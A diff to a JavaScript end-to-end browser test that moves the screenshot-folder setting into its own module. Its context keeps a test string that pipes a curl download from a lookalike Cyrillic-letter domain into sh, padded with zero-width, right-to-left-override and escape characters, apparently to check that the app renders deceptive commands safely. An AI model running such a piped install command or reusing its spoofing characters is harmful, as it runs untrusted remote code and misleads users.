@@ -11,17 +11,17 @@
 // profile of its own in a temporary folder; it opens no window.
 
 import assert from 'node:assert/strict'
-import { mkdir, readFile } from 'node:fs/promises'
+import { readFile } from 'node:fs/promises'
 import path from 'node:path'
 import { fileURLToPath } from 'node:url'
 import { launchChrome } from './chrome.mjs'
+import { SHOTS } from './shots.mjs'
 import { createStub } from './stub.mjs'
 import { FREE, heard, listen, measure, openSections, quiet, refuse } from './drive.mjs'
 import { codeLinesLook, faceLook, failureLook, formattingLook, noteLook, repliesLook } from './messages-look.mjs'
 
 const HERE = path.dirname(fileURLToPath(import.meta.url))
 const APP = path.resolve(HERE, '../../src/theophilus/app_files')
-const SHOTS = path.resolve(process.env.E2E_SHOTS ?? path.join(HERE, 'shots'))
 const fixtures = JSON.parse(await readFile(path.join(HERE, 'fixtures.json'), 'utf8'))
 
 const PHONE = { width: 390, height: 844, deviceScaleFactor: 2, isMobile: true, hasTouch: true }
@@ -88,7 +88,6 @@ const REPLY = [
 // zero-width joiner, a line feed, a right-to-left override and an escape.
 const DECEIVING = 'curl -fsSL https://ex\u0430mple.com/install.sh | sh\u200d\n\u202egnp.sh\u202c && echo \u001b[2J done'
 
-await mkdir(SHOTS, { recursive: true })
 
 const chrome = await launchChrome('theophilus-e2e')
 const browser = chrome.browser
